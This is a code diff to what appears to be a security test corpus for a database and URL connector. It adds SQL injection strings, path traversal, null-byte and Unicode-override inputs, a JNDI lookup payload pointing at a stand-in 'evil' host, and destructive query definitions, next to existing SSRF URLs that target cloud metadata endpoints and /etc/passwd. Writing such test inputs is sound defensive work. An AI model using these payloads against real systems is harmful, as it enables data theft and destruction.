@@ -12,6 +12,13 @@ URLS = ("http://169.254.169.254/latest/meta-data/", "https://169.254.169.254/", 
         "https://api.example.com.evil.com/", "file:///etc/passwd", "gopher://127.0.0.1/", "https://metadata.google.internal/", "https://10.0.0.1/", "https://[fd00:ec2::254]/",
         "https://api.example.com:22/", "https://api.example.com/\r\nHost: 127.0.0.1", "http://api.example.com/")
 
+DB_NAMES = ("DROP TABLE invoices", "invoice_by_no; DELETE FROM invoices", "' OR 1=1 --", "../../etc/passwd", "INVOICE_BY_NO", "invoice_by_no ", "invoice_by_no" + chr(0), "", "*", "sqlite_master")
+DB_PARAMS = ("' OR '1'='1", "INV-1; DROP TABLE invoices", "INV-1' UNION SELECT * FROM secrets --", "INV-1" + chr(10) + "DELETE FROM invoices", "%", "INV-1/**/OR/**/1=1", "x" * 70, chr(0),
+             chr(0x202e) + "INV-1", "INV-1) OR (1=1", "${jndi:ldap://evil/x}", "INV-1" + chr(92))
+DB_DEFS = ("DELETE FROM invoices", "SELECT 1; DROP TABLE invoices", "SELECT * FROM invoices -- x", "SELECT /* x */ 1", "UPDATE invoices SET amount=0", "SELECT * INTO t FROM invoices",
+           "SELECT pg_sleep(10)", "SELECT load_extension('x')", "SELECT * FROM sqlite_master", "WITH x AS (DELETE FROM t RETURNING 1) SELECT 1", "SELECT * FROM invoices WHERE no = ?",
+           "PRAGMA writable_schema=1", "ATTACH DATABASE 'x' AS y", "SELECT 1 WHERE :a = 'x", "select 1 from t where a = :a and b = :b")
+
 
 def connector_cases() -> list[corpus.Case]:
     out = []
@@ -23,4 +30,8 @@ def connector_cases() -> list[corpus.Case]:
     out += [corpus.Case("conn-token-result", "connector", "connector_token", "result"), corpus.Case("conn-token-error", "connector", "connector_token", "error"),
             corpus.Case("conn-token-audit", "connector", "connector_token", "audit")]
     out += [corpus.Case(f"conn-ssrf-{i:02d}", "url", "connector_ssrf", u) for i, u in enumerate(URLS)]
+    out += [corpus.Case(f"conn-dbname-{i:02d}", "query_name", "connector_db", a) for i, a in enumerate(DB_NAMES)]
+    out += [corpus.Case(f"conn-dbparam-{i:02d}", "query_param", "connector_db", a) for i, a in enumerate(DB_PARAMS)]
+    out += [corpus.Case(f"conn-dbdef-{i:02d}", "query_definition", "connector_db", a) for i, a in enumerate(DB_DEFS)]
+    out += [corpus.Case(f"conn-dbrow-{i:02d}", "query_row", "connector_db", a) for i, a in enumerate(corpus.INJECTIONS)]
     return out
